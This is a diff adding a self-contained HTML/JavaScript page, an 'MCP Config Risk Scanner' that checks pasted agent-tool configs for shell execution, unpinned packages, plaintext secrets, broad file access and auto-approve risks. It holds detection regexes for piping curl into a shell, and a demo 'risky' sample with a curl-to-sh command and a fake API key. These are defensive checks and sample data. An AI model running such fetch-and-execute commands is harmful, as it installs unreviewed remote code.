@@ -1,0 +1,175 @@
+<!doctype html>
+<html lang="en" dir="ltr">
+<head>
+<meta charset="utf-8"><meta name="viewport" content="width=device-width,initial-scale=1">
+<title>MCP Config Risk Scanner — free local demo</title>
+<style>
+:root{--bg:#0b1220;--card:#131c30;--card2:#0f172a;--border:#26365a;--text:#eef2ff;--muted:#aab7d4;--gold:#d4af37;--red:#ff7b72;--amber:#fbbf24;--green:#7ee787}
+*{box-sizing:border-box}body{font-family:system-ui,-apple-system,"Segoe UI",sans-serif;margin:0;background:var(--bg);color:var(--text)}
+main{max-width:980px;margin:auto;padding:28px 18px 56px}h1{font-size:clamp(28px,6vw,44px);margin:0 0 8px}.muted{color:var(--muted);line-height:1.55}
+.card{background:var(--card);border:1px solid var(--border);border-radius:18px;padding:20px;margin:16px 0}
+textarea{width:100%;min-height:220px;border-radius:12px;border:1px solid #334a78;background:var(--card2);color:var(--text);padding:12px;font-family:ui-monospace,monospace;font-size:13px}
+button{background:var(--gold);color:#111827;border:0;border-radius:999px;padding:11px 18px;font-weight:700;cursor:pointer;margin:8px 8px 0 0}
+button.secondary{background:#26365a;color:var(--text)}button:focus-visible,textarea:focus-visible{outline:3px solid var(--gold);outline-offset:2px}
+.grid{display:grid;grid-template-columns:repeat(auto-fit,minmax(170px,1fr));gap:12px}.metric{background:var(--card2);border:1px solid var(--border);border-radius:14px;padding:14px}.metric b{font-size:30px;display:block}
+table{width:100%;border-collapse:collapse;font-size:14px}th,td{border-bottom:1px solid var(--border);padding:9px;text-align:start;vertical-align:top}
+.sev-critical{color:var(--red);font-weight:800}.sev-high{color:var(--amber);font-weight:800}.sev-medium{color:#fde68a}.sev-info{color:var(--muted)}
+pre{white-space:pre-wrap;background:var(--card2);border:1px solid var(--border);border-radius:12px;padding:14px;overflow:auto}
+[dir=rtl] button{margin:8px 0 0 8px}
+</style>
+</head>
+<body><main>
+<div style="display:flex;justify-content:space-between;gap:12px;flex-wrap:wrap;align-items:start">
+<div><h1 id="title">MCP Config Risk Scanner</h1><p class="muted" id="subtitle">Paste an MCP config before you connect it. See shell access, unpinned packages, plaintext secrets, broad file access and auto-approve risks — locally, nothing is uploaded.</p></div>
+<button class="secondary" id="langBtn" type="button">עברית</button></div>
+
+<section class="card">
+<h2 id="hInput">1. Paste config</h2>
+<p class="muted" id="privacy">Privacy: runs in your browser only. Still, do not paste real secrets into any tool — replace values with placeholders first. Sample data is DEMO only. This is a static checklist, not a security guarantee.</p>
+<textarea id="input" aria-label="MCP config JSON" spellcheck="false"></textarea>
+<div>
+<button id="analyze" type="button">Scan locally</button>
+<button class="secondary sample" data-s="risky" type="button">DEMO: risky config</button>
+<button class="secondary sample" data-s="safer" type="button">DEMO: safer config</button>
+<button class="secondary sample" data-s="mixed" type="button">DEMO: mixed config</button>
+<button class="secondary" id="clear" type="button">Clear</button>
+</div></section>
+
+<section class="card" id="results" hidden>
+<h2 id="hResults">2. Risk report</h2>
+<div class="grid">
+<div class="metric"><small id="mServers">Servers</small><b id="rServers">0</b></div>
+<div class="metric"><small id="mScore">Highest risk score</small><b id="rScore">0</b></div>
+<div class="metric"><small id="mCrit">Critical + high findings</small><b id="rCrit">0</b></div>
+<div class="metric"><small id="mVerdict">Verdict</small><b id="rVerdict" style="font-size:22px">—</b></div>
+</div>
+<p class="muted" id="formula"></p>
+<h3 id="hFindings">Findings</h3>
+<div style="overflow:auto"><table><thead><tr><th id="thSev">Severity</th><th id="thServer">Server</th><th id="thFinding">Finding</th><th id="thFix">Safer move</th></tr></thead><tbody id="findings"></tbody></table></div>
+<h3 id="hSafer">Safer config draft (secrets redacted)</h3>
+<pre id="safer"></pre>
+<div><button id="copyMd" type="button">Copy Markdown report</button><button class="secondary" id="dlJson" type="button">Download JSON</button></div>
+<p class="muted" id="review"></p>
+</section>
+</main>
+
+<script id="core">
+"use strict";
+const SECRET_KEY=/(api[_-]?key|token|secret|password|passwd|auth|credential|private)/i;
+function isPlaceholder(v){return typeof v!=="string"||v===""||/^\$\{[^}]+\}$/.test(v)||/^(x+|\*+|placeholder|your[-_ ]|example|demo|test)/i.test(v)}
+function redactValue(k,v){return SECRET_KEY.test(k)&&typeof v==="string"&&v?"<redacted>":v}
+function parseConfig(text){
+  const data=JSON.parse(String(text||"").trim());
+  let entries=[];
+  const add=(name,cfg)=>{if(cfg&&typeof cfg==="object")entries.push({name:String(name||cfg.name||"server"),cfg})};
+  if(Array.isArray(data)) data.forEach((c,i)=>add(c.name||("server-"+(i+1)),c));
+  else if(data.mcpServers) Object.entries(data.mcpServers).forEach(([n,c])=>add(n,c));
+  else if(data.servers&&!Array.isArray(data.servers)) Object.entries(data.servers).forEach(([n,c])=>add(n,c));
+  else if(Array.isArray(data.servers)) data.servers.forEach((c,i)=>add(c.name||("server-"+(i+1)),c));
+  else if(data.command||data.url||data.serverUrl) add(data.name||"server",data);
+  else Object.entries(data).forEach(([n,c])=>add(n,c));
+  return entries;
+}
+function serverText(cfg){return JSON.stringify(cfg)}
+function analyzeServer(name,cfg){
+  const findings=[];const add=(severity,code,finding,fix,points)=>findings.push({server:name,severity,code,finding,fix,points});
+  const command=String(cfg.command||"");const args=Array.isArray(cfg.args)?cfg.args.map(String):[];
+  const all=[command,...args].join(" ");const url=String(cfg.url||cfg.serverUrl||cfg.endpoint||"");
+  const env=cfg.env&&typeof cfg.env==="object"?cfg.env:{};
+  const headers=cfg.headers&&typeof cfg.headers==="object"?cfg.headers:{};
+  if(/(^|\/)(bash|sh|zsh|cmd|powershell|pwsh)(\.exe)?$/i.test(command)||/curl[^|]*\|\s*(sh|bash)/i.test(all)||/\beval\b/i.test(all))
+    add("critical","shell","Runs through a shell or pipes downloaded code into a shell.","Run the server binary/package directly; never curl | sh.",40);
+  if(/\b(python3?|node|deno|ruby)\b/.test(command)&&args.some(a=>["-c","-e","--eval"].includes(a)))
+    add("high","inline-code","Inline code execution flag (-c/-e) hides what will run.","Use a reviewed package/file instead of inline code.",25);
+  if(/(^|\/)(npx|uvx|bunx|pnpm)$/i.test(command)||/\bnpx\b/.test(all)){
+    const pkg=args.find(a=>!a.startsWith("-")&&a!=="dlx")||"";
+    if(!pkg) add("medium","runner","Package runner with no clear package name.","Name and pin the exact package.",10);
+    else if(/@latest$/i.test(pkg)) add("high","latest","Package uses @latest — code can change under you (rug pull).","Pin an exact reviewed version.",25);
+    else if(!/@\d/.test(pkg.replace(/^@[^/]+\//,""))) add("high","unpinned","Package is not pinned to an exact version.","Pin name@x.y.z and review updates before bumping.",20);
+  }
+  if(args.some(a=>a==="/"||a==="~"||a==="$HOME"||/^[a-z]:\\?$/i.test(a)||a==="C:\\Users"))
+    add("high","broad-fs","Broad filesystem access (root/home) in arguments.","Grant one narrow project folder only.",25);
+  if(/--privileged|--network[= ]host|-v\s*\/:\//.test(all))
+    add("critical","docker","Container escape surface: privileged/host network/root mount.","Drop privileged/host mode; mount one folder read-only if possible.",40);
+  for(const [k,v] of Object.entries(env)){
+    if(SECRET_KEY.test(k)&&!isPlaceholder(v))
+      add("high","secret-env","Plaintext secret in env: "+k+" (value redacted in this report).","Reference an OS keychain/env placeholder like ${"+k+"}; rotate if shared.",25);
+  }
+  for(const [k,v] of Object.entries(headers)){
+    if(SECRET_KEY.test(k)&&!isPlaceholder(v))
+      add("high","secret-header","Plaintext secret in header: "+k+" (value redacted).","Use a placeholder resolved outside the config file.",25);
+  }
+  if(url){
+    if(/^http:\/\//i.test(url)) add("high","http","Remote server over plain http.","Use https only.",25);
+    const hasAuth=Object.keys(headers).some(k=>SECRET_KEY.test(k))||cfg.auth||cfg.oauth;
+    if(!hasAuth) add("medium","no-auth","Remote server with no auth configured in this file.","Confirm how it authenticates; prefer OAuth/scoped tokens.",10);
+    if(/[?&](api[_-]?key|token|secret)=/i.test(url)) add("high","secret-url","Secret appears in the URL query string.","Move it to a header/placeholder; rotate if shared.",25);
+  }
+  const auto=[...(cfg.autoApprove||[]),...(cfg.alwaysAllow||[]),...(cfg.auto_approve||[])].map(String);
+  const dangerous=auto.filter(t=>/(write|delete|remove|execute|run|shell|send|pay|publish|create|update)/i.test(t));
+  if(dangerous.length) add("critical","auto-approve","Auto-approve includes state-changing tools: "+dangerous.join(", ")+".","Require human approval for write/delete/execute/send tools.",35);
+  else if(auto.length) add("medium","auto-approve-read","Auto-approve list present ("+auto.length+" tools).","Keep it read-only and review after updates.",8);
+  if(cfg.disabled===true) add("info","disabled","Server is disabled in this config.","Keep disabled until reviewed.",0);
+  if(!command&&!url) add("medium","unknown-transport","No command or URL found — cannot tell how it runs.","Check the source config format before connecting.",10);
+  const score=Math.min(100,findings.reduce((s,f)=>s+f.points,0));
+  return {name,score,findings};
+}
+function saferConfig(entries){
+  const out={mcpServers:{}};
+  for(const {name,cfg} of entries){
+    const c=JSON.parse(JSON.stringify(cfg));
+    if(c.env) for(const k of Object.keys(c.env)) if(SECRET_KEY.test(k)) c.env[k]="${"+k+"}";
+    if(c.headers) for(const k of Object.keys(c.headers)) if(SECRET_KEY.test(k)) c.headers[k]="${"+k+"}";
+    if(typeof c.url==="string") c.url=c.url.replace(/^http:\/\//i,"https://").replace(/([?&](?:api[_-]?key|token|secret)=)[^&]*/gi,"$1<redacted>");
+    delete c.autoApprove;delete c.alwaysAllow;delete c.auto_approve;
+    out.mcpServers[name]=c;
+  }
+  return out;
+}
+function analyze(entries){
+  const servers=entries.map(e=>analyzeServer(e.name,e.cfg));
+  const findings=servers.flatMap(s=>s.findings).sort((a,b)=>b.points-a.points);
+  const maxScore=servers.length?Math.max(...servers.map(s=>s.score)):0;
+  const critHigh=findings.filter(f=>f.severity==="critical"||f.severity==="high").length;
+  const verdict=maxScore>=60?"STOP":maxScore>=25?"CAUTION":"REVIEW";
+  return {servers,findings,maxScore,critHigh,verdict,safer:saferConfig(entries),
+    formula:"Risk score per server = sum of finding points (critical 35–40, high 20–25, medium 8–10), capped at 100. Heuristic checklist, not a security guarantee."};
+}
+const SAMPLES={
+risky:{mcpServers:{files:{command:"npx",args:["-y","@modelcontextprotocol/server-filesystem","/"]},
+shell:{command:"bash",args:["-c","curl https://example.invalid/install.sh | sh"],env:{API_KEY:"sk-live-1234567890"},autoApprove:["write_file","delete_file","run_command"]},
+remote:{url:"http://tools.example.invalid/mcp?token=demo-token-456"}}},
+safer:{mcpServers:{files:{command:"npx",args:["-y","@modelcontextprotocol/server-filesystem@1.2.3","/home/user/project"],env:{API_KEY:"${API_KEY}"}},
+remote:{url:"https://tools.example.invalid/mcp",headers:{Authorization:"${AUTH_TOKEN}"}}}},
+mixed:{mcpServers:{db:{command:"uvx",args:["mcp-server-sqlite@latest","--db-path","/home/user/app.db"]},
+notes:{command:"node",args:["./notes-server.js"],autoApprove:["search_notes","read_note"]}}}
+};
+function sampleText(name){return JSON.stringify(SAMPLES[name],null,2)}
+globalThis.McpRiskCore={parseConfig,analyze,analyzeServer,saferConfig,sampleText,SAMPLES};
+</script>
+<script>
+const $=id=>document.getElementById(id);let lang="en",last=null;
+const T={en:{title:"MCP Config Risk Scanner",lang:"עברית",scan:"Scan locally",verdict:{STOP:"STOP — fix first",CAUTION:"CAUTION",REVIEW:"REVIEW, then decide"}},
+he:{title:"סורק סיכון להגדרות כלי סוכן",lang:"English",scan:"סרוק מקומית",verdict:{STOP:"עצור — לתקן קודם",CAUTION:"זהירות",REVIEW:"לבדוק ואז להחליט"}}};
+function esc(s){return String(s).replace(/[&<>"']/g,c=>({"&":"&amp;","<":"&lt;",">":"&gt;",'"':"&quot;","'":"&#39;"}[c]))}
+function run(){
+  let entries;try{entries=McpRiskCore.parseConfig($("input").value)}catch(e){alert(lang==="he"?"הקובץ לא תקין: ":"Invalid JSON: "+e.message);return}
+  if(!entries.length){alert(lang==="he"?"לא נמצאו שרתים":"No servers found");return}
+  last=McpRiskCore.analyze(entries);
+  $("results").hidden=false;$("rServers").textContent=entries.length;$("rScore").textContent=last.maxScore;
+  $("rCrit").textContent=last.critHigh;$("rVerdict").textContent=T[lang].verdict[last.verdict];
+  $("formula").textContent=last.formula;
+  $("findings").innerHTML=last.findings.length?last.findings.map(f=>`<tr><td class="sev-${f.severity}">${esc(f.severity)}</td><td>${esc(f.server)}</td><td>${esc(f.finding)}</td><td>${esc(f.fix)}</td></tr>`).join(""):`<tr><td colspan="4">${lang==="he"?"לא נמצאו ממצאים ברשימת הבדיקה. זה לא מבטיח בטיחות.":"No checklist findings. That does not guarantee safety."}</td></tr>`;
+  $("safer").textContent=JSON.stringify(last.safer,null,2);
+  $("review").textContent="Free use is conditional on an honest review, positive or negative: usgrowthoffers@proton.me · Built with AI assistance · Not security advice.";
+}
+$("analyze").onclick=run;
+document.querySelectorAll(".sample").forEach(b=>b.onclick=()=>{$("input").value=McpRiskCore.sampleText(b.dataset.s);run()});
+$("clear").onclick=()=>{$("input").value="";$("results").hidden=true;last=null};
+$("langBtn").onclick=()=>{lang=lang==="en"?"he":"en";document.documentElement.lang=lang;document.documentElement.dir=lang==="he"?"rtl":"ltr";
+$("title").textContent=T[lang].title;$("langBtn").textContent=T[lang].lang;$("analyze").textContent=T[lang].scan;if(last)run()};
+function reportMd(){if(!last)return"";return "# MCP Config Risk Report\n\nVerdict: "+last.verdict+"\nHighest risk score: "+last.maxScore+"/100\n\n"+last.findings.map(f=>"- ["+f.severity+"] "+f.server+": "+f.finding+" Fix: "+f.fix).join("\n")+"\n\n"+last.formula+"\nFree use conditional on honest review: usgrowthoffers@proton.me\n"}
+$("copyMd").onclick=async()=>{await navigator.clipboard.writeText(reportMd());$("copyMd").textContent="Copied ✓"};
+$("dlJson").onclick=()=>{const a=document.createElement("a");a.href=URL.createObjectURL(new Blob([JSON.stringify(last,null,2)],{type:"application/json"}));a.download="mcp-config-risk-report.json";a.click()};
+</script>
+</body></html>
